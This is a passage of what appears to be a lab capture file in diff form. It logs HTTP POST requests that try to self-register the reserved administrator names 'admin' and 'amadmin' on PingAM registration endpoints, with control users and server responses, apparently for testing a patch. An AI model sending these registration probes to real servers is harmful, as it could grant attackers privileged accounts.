+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":400,\"message\":\"The user name amadmin is reserved.\",\"reason\":\"Bad Request\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 82,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "82",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "98b9129b1662b6351c809168b3b6326a41d777a1e297934dacb8031d1876d6f5",
+   "status": 400,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"state\":\"already-registered\",\"status\":{\"success\":true},\"tag\":\"end\",\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"uuid\":\"80f0af9e-3ccd-549d-8edd-645f1ca86def\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 167,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "167",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "55b2ac5259c36c51ffa190f292fac268d6b19df585d126eaeb247bbed37b53c6",
+   "status": 200,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"state\":\"already-registered\",\"status\":{\"success\":true},\"tag\":\"end\",\"type\":\"selfRegistration\",\"userName\":\"admin\",\"uuid\":\"903b92a6-f253-5766-b96a-db184463ad93\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 159,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "159",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "dcf44cfdb9ca7305b90e7dcf2cb37f082851d9119b44a63435e44c09030ac542",
+   "status": 200,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":400,\"message\":\"The user name amadmin is reserved.\",\"reason\":\"Bad Request\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 82,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "82",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "98b9129b1662b6351c809168b3b6326a41d777a1e297934dacb8031d1876d6f5",
+   "status": 400,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"state\":\"already-registered\",\"status\":{\"success\":true},\"tag\":\"end\",\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"uuid\":\"80f0af9e-3ccd-549d-8edd-645f1ca86def\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 167,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "167",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "55b2ac5259c36c51ffa190f292fac268d6b19df585d126eaeb247bbed37b53c6",
+   "status": 200,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"state\":\"already-registered\",\"status\":{\"success\":true},\"tag\":\"end\",\"type\":\"selfRegistration\",\"userName\":\"admin\",\"uuid\":\"903b92a6-f253-5766-b96a-db184463ad93\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 159,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "159",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "dcf44cfdb9ca7305b90e7dcf2cb37f082851d9119b44a63435e44c09030ac542",
+   "status": 200,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":400,\"message\":\"The user name amadmin is reserved.\",\"reason\":\"Bad Request\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 82,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "82",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "98b9129b1662b6351c809168b3b6326a41d777a1e297934dacb8031d1876d6f5",
+   "status": 400,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"state\":\"already-registered\",\"status\":{\"success\":true},\"tag\":\"end\",\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"uuid\":\"80f0af9e-3ccd-549d-8edd-645f1ca86def\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 167,
+   "group": "positive",
+   "headers": {
+    "Content-Length": "167",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/selfservice/userRegistration?_action=submitRequirements",
+   "sha256": "55b2ac5259c36c51ffa190f292fac268d6b19df585d126eaeb247bbed37b53c6",
+   "status": 200,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 128,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "128",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/selfservice/userRegistration",
+   "sha256": "e7dd8aec09f64d4b9ae9aba933d30e89d1d42cb7834771c8276f1925bd86defa",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 128,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "128",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/selfservice/userRegistration",
+   "sha256": "e7dd8aec09f64d4b9ae9aba933d30e89d1d42cb7834771c8276f1925bd86defa",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 128,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "128",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/selfservice/userRegistration",
+   "sha256": "e7dd8aec09f64d4b9ae9aba933d30e89d1d42cb7834771c8276f1925bd86defa",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 116,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "116",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/selfservice/userRegistration",
+   "sha256": "f3dab83bbbf2080df943bdbda23c8cc1af8cafa847773522edfdf7ea832e15fc",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 116,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "116",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/selfservice/userRegistration",
+   "sha256": "f3dab83bbbf2080df943bdbda23c8cc1af8cafa847773522edfdf7ea832e15fc",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 116,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "116",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/selfservice/userRegistration",
+   "sha256": "f3dab83bbbf2080df943bdbda23c8cc1af8cafa847773522edfdf7ea832e15fc",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/realms/root/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 125,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "125",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/selfservice/userRegistration",
+   "sha256": "f07d69d881a04eab15a22ae3e227756368f58d696e27fe10847b042295d3eb63",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/realms/root/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 125,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "125",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/selfservice/userRegistration",
+   "sha256": "f07d69d881a04eab15a22ae3e227756368f58d696e27fe10847b042295d3eb63",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/realms/root/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 125,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "125",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/selfservice/userRegistration",
+   "sha256": "f07d69d881a04eab15a22ae3e227756368f58d696e27fe10847b042295d3eb63",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 113,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "113",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/selfservice/userRegistration",
+   "sha256": "3c65596a82fb4ba9e9d86eefcd283a3f311182e609f306fc7e0a08486f450383",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 113,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "113",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/selfservice/userRegistration",
+   "sha256": "3c65596a82fb4ba9e9d86eefcd283a3f311182e609f306fc7e0a08486f450383",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/selfservice/userRegistration\",\"reason\":\"Not Found\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 113,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "113",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/selfservice/userRegistration",
+   "sha256": "3c65596a82fb4ba9e9d86eefcd283a3f311182e609f306fc7e0a08486f450383",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/selfservice/userRegistration?_action=verifyRequirements\",\"reason\":\"Not Found\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 155,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "155",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/selfservice/userRegistration?_action=verifyRequirements",
+   "sha256": "f33b69991912adcdb082d6fd13aeddd9cbf37bcef2df4ff8b9aa075753b088dc",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/selfservice/userRegistration?_action=verifyRequirements\",\"reason\":\"Not Found\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 155,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "155",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/selfservice/userRegistration?_action=verifyRequirements",
+   "sha256": "f33b69991912adcdb082d6fd13aeddd9cbf37bcef2df4ff8b9aa075753b088dc",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/selfservice/userRegistration?_action=verifyRequirements\",\"reason\":\"Not Found\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 155,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "155",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/selfservice/userRegistration?_action=verifyRequirements",
+   "sha256": "f33b69991912adcdb082d6fd13aeddd9cbf37bcef2df4ff8b9aa075753b088dc",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/users\",\"reason\":\"Not Found\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 105,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "105",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/users",
+   "sha256": "0dfcddaa9851127bf472d0895d362cbf200a6e89e5d9b79a52df4c1d674b23a5",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/users\",\"reason\":\"Not Found\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 105,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "105",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/users",
+   "sha256": "0dfcddaa9851127bf472d0895d362cbf200a6e89e5d9b79a52df4c1d674b23a5",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"ff-lab-normal\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Normal\"],\"givenname\":[\"Control\"]},\"mail\":[\"control@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /am/json/realms/root/users\",\"reason\":\"Not Found\"}",
+   "body_sha256": "1257d12a566124675de832113977cddc6e6c4d665d7699efdcfe94e544dd1ad6",
+   "bytes": 105,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "105",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/am/json/realms/root/users",
+   "sha256": "0dfcddaa9851127bf472d0895d362cbf200a6e89e5d9b79a52df4c1d674b23a5",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"admin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/realms/root/users\",\"reason\":\"Not Found\"}",
+   "body_sha256": "6d99db5dc74818222da43395e23ef7e3a2b22eb3d981987b9553d5ad3a4b0840",
+   "bytes": 102,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "102",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/users",
+   "sha256": "3a10fbc3b2397781d4324df4753ff5ad4d98ecb2e7fe66c4afc9b75b1c72a77a",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
+   "body": "{\"type\":\"selfRegistration\",\"userName\":\"amadmin\",\"userPassword\":{\"value\":\"Passw0rd!~ff-lab\"},\"coreIntlAttributes\":{\"sn\":[\"Probe\"],\"givenname\":[\"Lab\"]},\"mail\":[\"lab@fleet-filter.invalid\"]}",
+   "body_preview": "{\"code\":404,\"message\":\"No resource matched the request: /json/realms/root/users\",\"reason\":\"Not Found\"}",
+   "body_sha256": "502e617b0f7adc4486cbe33e4480473581fa1c0624af5a19469cf1b946dd1b32",
+   "bytes": 102,
+   "group": "negative",
+   "headers": {
+    "Content-Length": "102",
+    "Content-Type": "application/json",
+    "Date": "Sun, 20 Dec 2026 11:46:16 GMT",
+    "Server": "PingAM 8.1.1 amserver with the reserved-name check applied"
+   },
+   "method": "POST",
+   "request": "/json/realms/root/users",
+   "sha256": "3a10fbc3b2397781d4324df4753ff5ad4d98ecb2e7fe66c4afc9b75b1c72a77a",
+   "status": 404,
+   "variant": "self_service_user_registration_submission"
+  },
+  {
+   "arm": "patched",
